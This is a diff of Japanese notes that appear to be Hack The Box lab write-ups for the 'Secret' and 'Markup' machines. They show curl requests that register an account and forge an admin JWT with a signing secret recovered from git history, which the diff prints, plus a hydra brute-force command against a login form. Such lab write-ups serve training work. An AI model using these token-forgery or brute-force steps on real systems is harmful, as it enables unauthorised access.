@@ -73,19 +73,19 @@ WEBサイトは、APIのドキュメントページのようだ。
 
 ドキュメントを見て、アカウントの登録APIを試してみると、作れた。
 
-```
+```text
 curl  -X POST -H 'Content-Type: application/json'  http://secret.htb:3000/api/user/register  -d '{"name": "yamada","email": "yamada@dasith.works","password": "yamada"}'
 ```
 
 ログインするとJWT(Json Web Token)も得られた。
-```
+```text
 lqq(kali? kali)-[~/htb/secret]
 mq$ curl  -X POST -H 'Content-Type: application/json'  http://secret.htb:3000/api/user/login  -d '{"email": "yamada@dasith.works","password": "yamada"}'
 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoieWFtYWRhIiwiZW1haWwiOiJ5YW1hZGFAZGFzaXRoLndvcmtzIiwiaWF0IjoxNjQyOTE5NDI1fQ.GQiYkInO-uKkX6Zgap4t9DuoBxu1DJzuG9KRyN67dBc
 ```
 
 normalユーザーの情報があられた。
-```
+```text
 lqq(kali? kali)-[~/htb/secret]
 mq$ curl  -X GET -H 'Content-Type: application/json' -H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoieWFtYWRhIiwiZW1haWwiOiJ5YW1hZGFAZGFzaXRoLndvcmtzIiwiaWF0IjoxNjQyOTE5NDI1fQ.GQiYkInO-uKkX6Zgap4t9DuoBxu1DJzuG9KRyN67dBc'  http://secret.htb:3000/api/priv
 {"role":{"role":"you are normal user","desc":"yamada"}}
@@ -106,10 +106,46 @@ JWTのログイン名だけを変更するだけでログインできるので�
 
 このJWTでイケるかと思いきやNGとなった。
 
-```
+```text
 $ curl  -X GET -H 'Content-Type: application/json' -H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InlhbWFkYUBkYXNpdGgud29ya3MiLCJpYXQiOjE2NDI5MTk0MjV9.9bSXRjdaB54DYpjA1T87ts7vCqwiDi41PycuG1-BFDY'  http://secret.htb:3000/api/priv
 Invalid Token
 ```
+
+.envファイルに```TOKEN_SECRET=secret```とある。
+Gitのlogを見てみると、怪しいログがある。
+```text
+commit 67d8da7a0e53d8fadeb6b36396d86cdcd4f6ec78
+Author: dasithsv <dasithsv@gmail.com>
+Date:   Fri Sep 3 11:30:17 2021 +0530
+
+    removed .env for security reasons
+```
+
+diffを見てみると、Tokenが記載されていた。
+```text
+-TOKEN_SECRET = gXr67TtoQL8TShUc8XYsK2HvsBYfyQSFCFZe4MQp7gRpFuMkKjcM72CNQN4fMfbZEKx4i7YiWuNAkmuTcdEriCMm9vPAYkhpwPTiuVwVhvwE
++TOKEN_SECRET = secret
+```
+
+上記Tokenを含めたJWTを作る。
+
+![[assets/Pasted image 20220123164336.png]]
+
+作ったJWTで試してみると、認証を通すことができた。
+```text
+$ curl  -X GET -H 'Content-Type: application/json' \
+-H 'auth-token: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJfaWQiOiI2MWVjZjU2NWMzNGJhYjA0NWU4MWE2YjYiLCJuYW1lIjoidGhlYWRtaW4iLCJlbWFpbCI6InlhbWFkYUBkYXNpdGgud29ya3MiLCJpYXQiOjE2NDI5MTk0MjV9.GkxnF5HsyfiSXvL_XoqQ0_fg5AAB7EuzGuFPKrkQ6n0' \
+http://secret.htb:3000/api/priv
+
+{"creds":{"role":"admin","username":"theadmin","desc":"welcome back admin"}}                                         
+```
+
+
+
+
+
+
+
 
 
 
@@ -122,7 +158,7 @@ password: tekitou
 ### ブラウザにログインして、それっぽいID/PWで試し見る
 #hydra で事前に用意したID/Passのそれぞれの組み合わせでログインできないかBruteForceで試す。
 
-```
+```text
 ┌──(kali㉿kali)-[~/htb/markup]
 └─$ hydra -L ids.txt -P pass.txt 10.129.95.225 http-post-form "/:username=^USER^&password=^PASS^:Wrong Credentials"
 Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
